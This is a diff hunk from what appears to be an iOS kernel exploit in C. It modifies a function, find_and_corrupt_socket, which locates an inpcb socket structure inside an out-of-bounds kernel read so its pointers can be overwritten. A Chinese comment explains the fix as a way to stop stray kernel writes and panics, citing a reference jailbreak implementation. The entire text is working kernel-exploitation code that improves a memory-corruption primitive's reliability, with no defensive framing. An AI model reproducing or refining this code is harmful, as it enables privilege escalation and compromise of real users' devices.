@@ -124,13 +124,19 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
         // assume inpcb base was that, that's not true for < 17?
         found = memmem(read_buffer + search_start_idx, g_ctx.oob_size - search_start_idx, g_ctx.executable_name, strlen(g_ctx.executable_name));
         if (found != NULL) {
-            // hexdump(read_buffer, g_ctx.oob_size);
-            uint64_t found_offset = (uint8_t*)found - read_buffer;
-            void* filter_found = reverse_memmem(found, found_offset, &corrupted_filter_marker, sizeof(corrupted_filter_marker));
-            if (filter_found != NULL) {
-                uint64_t filter_offset = (uint8_t*)filter_found - read_buffer;
-                if (filter_offset >= offsets.inpcb_icmp6filt + 0x8) {
-                    pcb_start_offset = filter_offset - (offsets.inpcb_icmp6filt + 0x8);
+            /*
+             * BUILD 39：改回参考实现（opa334 / ClearSword 原始）的定位方式：
+             *   命中位置向下取整到 0x400，就是 inpcb 基址。
+             * 之前用 reverse_memmem 反搜 marker，基址可能偏几百字节，
+             * 写指针时就写到别的内核结构上 -> 读回不匹配 -> 重试 -> panic。
+             * 同时补上原版的结构校验：icmp6filt+8 必须非 0。
+             */
+            uint64_t cand = (uint64_t)((uint8_t*)found - read_buffer) & 0xFFFFFFFFFFFFFC00ULL;
+            if (cand + offsets.inpcb_icmp6filt + 16 <= g_ctx.oob_size) {
+                uint64_t probe = 0;
+                memcpy(&probe, read_buffer + cand + offsets.inpcb_icmp6filt + 8, sizeof(probe));
+                if (probe != 0) {
+                    pcb_start_offset = cand;
                     target_found = true;
                     break;
                 }
